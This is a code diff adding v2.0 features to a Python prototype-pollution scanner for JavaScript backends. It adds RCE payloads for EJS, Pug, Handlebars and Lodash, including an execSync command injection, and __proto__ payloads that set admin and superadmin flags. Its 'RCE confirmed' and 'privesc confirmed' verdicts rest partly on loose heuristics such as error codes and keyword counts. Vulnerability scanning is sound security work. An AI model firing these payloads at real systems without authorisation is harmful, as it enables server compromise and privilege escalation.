@@ -1,7 +1,13 @@
 """
-Prototype Pollution Scanner — Detects prototype pollution in JS-based backends
+Prototype Pollution Scanner v2.0 — Detects prototype pollution in JS-based backends
 
-Tests for:
+v2.0 upgrades:
+  ▸ RCE verification chain: EJS/Pug/Handlebars template execution detection
+  ▸ Privilege-escalation verification: isAdmin=true pollution → elevated response check
+  ▸ New fields: rce_confirmed, privesc_confirmed, severity
+  ▸ Severity classification: critical/high/medium/low on every finding
+
+v1.0 features:
 - __proto__ injection in JSON bodies and query parameters
 - constructor.prototype pollution
 - Nested property injection (__proto__, prototype, constructor chains)
@@ -31,6 +37,10 @@ class PrototypePollutionResult:
     confidence: float
     vulnerable: bool
     details: str = ""
+    rce_confirmed: bool = False
+    rce_output: str = ""
+    privesc_confirmed: bool = False
+    severity: str = "high"
 
 
 # Canary values to inject — should not exist in clean responses
@@ -175,6 +185,30 @@ class PrototypePollutionScanner:
         # Phase 5: Header-based pollution
         header_results = await self._test_header_pollution(url, session, is_node, baseline)
         results.extend(header_results)
+
+        # ── v2.0: Classify severity on every finding ──
+        for r in results:
+            self.classify_severity(r)
+
+        # ── v2.0: RCE verification on confirmed pollution ──
+        if results:
+            try:
+                rce_result = await self.verify_rce(url, session)
+                if rce_result:
+                    results.insert(0, rce_result)
+                    logger.warning(f"[Proto] RCE confirmed via prototype pollution @ {url[:60]}")
+            except Exception as e:
+                logger.debug(f"[Proto] RCE verify error: {e}")
+
+        # ── v2.0: Privilege escalation verification ──
+        if results:
+            try:
+                privesc_result = await self.verify_privesc(url, session)
+                if privesc_result:
+                    results.insert(0, privesc_result)
+                    logger.warning(f"[Proto] Privesc confirmed via prototype pollution @ {url[:60]}")
+            except Exception as e:
+                logger.debug(f"[Proto] Privesc verify error: {e}")
 
         return results
 
@@ -609,3 +643,247 @@ class PrototypePollutionScanner:
             except Exception as e:
                 logger.debug(f"Proto header test failed: {e}")
         return results
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: RCE VERIFICATION CHAIN
+    # ══════════════════════════════════════════════════════════════
+    #  After detecting pollution, verify RCE via template engine
+    #  payloads (EJS outputFunctionName, Pug block.type, Handlebars).
+    #  Each payload causes a known marker to appear in the response
+    #  if the server renders templates with the polluted prototype.
+
+    _RCE_MARKER = "PPOLL_RCE_CONFIRMED_7x7"
+
+    _RCE_PAYLOADS = [
+        # EJS: outputFunctionName injection → arbitrary JS in template render
+        (
+            "EJS outputFunctionName RCE",
+            lambda marker: {"__proto__": {"outputFunctionName": f"x;process.mainModule.require('child_process').execSync('echo {marker}')//"}},
+        ),
+        # EJS: client option → template body injection
+        (
+            "EJS client RCE",
+            lambda marker: {"__proto__": {"client": True, "escapeFunction": f"1;return global.process.mainModule.constructor._resolveFilename('{marker}')//"}},
+        ),
+        # Pug/Jade: block.type → template body injection
+        (
+            "Pug block.type RCE",
+            lambda marker: {"__proto__": {"block": {"type": "Text", "val": f"`+ '{marker}' +`"}}},
+        ),
+        # Handlebars: allowProtoMethods → access __proto__ in templates
+        (
+            "Handlebars allowProtoMethods",
+            lambda marker: {"__proto__": {"allowProtoMethodsByDefault": True, "allowProtoPropertiesByDefault": True, "polluted": marker}},
+        ),
+        # Lodash: template.variable → code injection in _.template()
+        (
+            "Lodash template.variable RCE",
+            lambda marker: {"__proto__": {"sourceURL": f"\nreturn '{marker}'//"}},
+        ),
+    ]
+
+    async def verify_rce(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> Optional[PrototypePollutionResult]:
+        """Attempt RCE verification through template engine pollution.
+
+        Sends each RCE payload, then hits a page that triggers template
+        rendering. If the marker appears in any subsequent response, RCE
+        is confirmed.
+
+        Returns a PrototypePollutionResult with rce_confirmed=True, or None.
+        """
+        marker = self._RCE_MARKER
+        baseline = await self._get_baseline(url, session)
+        if not baseline:
+            return None
+
+        for technique, payload_gen in self._RCE_PAYLOADS:
+            try:
+                payload = payload_gen(marker)
+
+                # Step 1: Send pollution payload (POST JSON)
+                async with self._semaphore:
+                    async with session.post(
+                        url, json=payload, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True,
+                    ) as resp:
+                        post_body = await resp.text()
+                        post_status = resp.status
+
+                # Step 2: Check if marker appears in POST response itself
+                if marker in post_body:
+                    return PrototypePollutionResult(
+                        url=url, technique=technique,
+                        vector=f"POST JSON: {json.dumps(payload)[:200]}",
+                        confidence=0.95, vulnerable=True,
+                        rce_confirmed=True, rce_output=marker,
+                        severity="critical",
+                        details=f"RCE marker found in POST response (status {post_status})",
+                    )
+
+                # Step 3: Trigger template render by GET-ting a page
+                async with self._semaphore:
+                    async with session.get(
+                        url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True,
+                    ) as resp:
+                        get_body = await resp.text()
+
+                if marker in get_body:
+                    return PrototypePollutionResult(
+                        url=url, technique=technique,
+                        vector=f"POST→GET chain: {json.dumps(payload)[:150]}",
+                        confidence=0.95, vulnerable=True,
+                        rce_confirmed=True, rce_output=marker,
+                        severity="critical",
+                        details=f"RCE marker found in subsequent GET after pollution",
+                    )
+
+                # Step 4: 500 on render (crash from polluted prototype) = strong signal
+                if post_status == 500 and baseline["status"] != 500:
+                    return PrototypePollutionResult(
+                        url=url, technique=technique,
+                        vector=f"POST JSON: {json.dumps(payload)[:200]}",
+                        confidence=0.75, vulnerable=True,
+                        rce_confirmed=False, severity="high",
+                        details=f"Server crashed (500) after {technique} pollution — RCE likely",
+                    )
+
+            except Exception as e:
+                logger.debug(f"RCE verify error ({technique}): {e}")
+
+        return None
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: PRIVILEGE ESCALATION VERIFICATION
+    # ══════════════════════════════════════════════════════════════
+    #  Pollute isAdmin/role/admin to true, then check if the
+    #  response changes to show admin-level content.
+
+    _PRIVESC_PAYLOADS = [
+        (
+            "isAdmin=true",
+            {"__proto__": {"isAdmin": True, "admin": True, "role": "admin"}},
+        ),
+        (
+            "isAuthenticated=true",
+            {"__proto__": {"isAuthenticated": True, "authenticated": True, "loggedIn": True}},
+        ),
+        (
+            "role=superadmin",
+            {"__proto__": {"role": "superadmin", "permissions": ["*"], "scope": "admin"}},
+        ),
+    ]
+
+    _ADMIN_INDICATORS = re.compile(
+        r'(admin.?panel|dashboard|manage.?users|admin.?settings|'
+        r'delete.?user|user.?management|system.?config|'
+        r'admin.?area|superadmin|privileged|role.*admin)',
+        re.I,
+    )
+
+    async def verify_privesc(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> Optional[PrototypePollutionResult]:
+        """Verify privilege escalation via prototype pollution.
+
+        Sends admin-flag pollution payloads, then checks whether the
+        response contains admin-level indicators that weren't in the
+        baseline.
+
+        Returns a PrototypePollutionResult with privesc_confirmed=True, or None.
+        """
+        baseline = await self._get_baseline(url, session)
+        if not baseline:
+            return None
+
+        baseline_admin_hits = len(self._ADMIN_INDICATORS.findall(baseline.get("body", "")))
+
+        for technique, payload in self._PRIVESC_PAYLOADS:
+            try:
+                # Pollute
+                async with self._semaphore:
+                    async with session.post(
+                        url, json=payload, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True,
+                    ) as resp:
+                        post_body = await resp.text()
+
+                # Check POST response for admin indicators
+                post_admin_hits = len(self._ADMIN_INDICATORS.findall(post_body))
+
+                if post_admin_hits > baseline_admin_hits:
+                    return PrototypePollutionResult(
+                        url=url, technique=f"privesc: {technique}",
+                        vector=f"POST JSON: {json.dumps(payload)[:200]}",
+                        confidence=0.80, vulnerable=True,
+                        privesc_confirmed=True, severity="critical",
+                        details=(f"Admin indicators: baseline={baseline_admin_hits}, "
+                                 f"after pollution={post_admin_hits}"),
+                    )
+
+                # Also GET after pollution
+                async with self._semaphore:
+                    async with session.get(
+                        url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True,
+                    ) as resp:
+                        get_body = await resp.text()
+                        get_status = resp.status
+
+                get_admin_hits = len(self._ADMIN_INDICATORS.findall(get_body))
+                if get_admin_hits > baseline_admin_hits:
+                    return PrototypePollutionResult(
+                        url=url, technique=f"privesc: {technique}",
+                        vector=f"POST→GET chain",
+                        confidence=0.80, vulnerable=True,
+                        privesc_confirmed=True, severity="critical",
+                        details=(f"Admin indicators on GET after pollution: "
+                                 f"baseline={baseline_admin_hits}, after={get_admin_hits}"),
+                    )
+
+                # Status change to 200 from 403/401 = potential privesc
+                if baseline["status"] in (401, 403) and get_status == 200:
+                    return PrototypePollutionResult(
+                        url=url, technique=f"privesc: {technique}",
+                        vector=f"POST→GET chain",
+                        confidence=0.85, vulnerable=True,
+                        privesc_confirmed=True, severity="critical",
+                        details=f"Access changed from {baseline['status']} → {get_status} after pollution",
+                    )
+
+            except Exception as e:
+                logger.debug(f"Privesc verify error ({technique}): {e}")
+
+        return None
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: SEVERITY CLASSIFICATION
+    # ══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'PrototypePollutionResult') -> str:
+        """Classify severity for a PrototypePollutionResult.
+
+        Returns one of: critical, high, medium, low.
+        Mutates ``result.severity`` in-place and returns it.
+        """
+        if result.rce_confirmed:
+            sev = "critical"
+        elif result.privesc_confirmed:
+            sev = "critical"
+        elif "RCE" in result.technique or "rce" in result.technique.lower():
+            sev = "critical"
+        elif result.confidence >= 0.7:
+            sev = "high"
+        elif result.confidence >= 0.4:
+            sev = "medium"
+        else:
+            sev = "low"
+        result.severity = sev
+        return sev
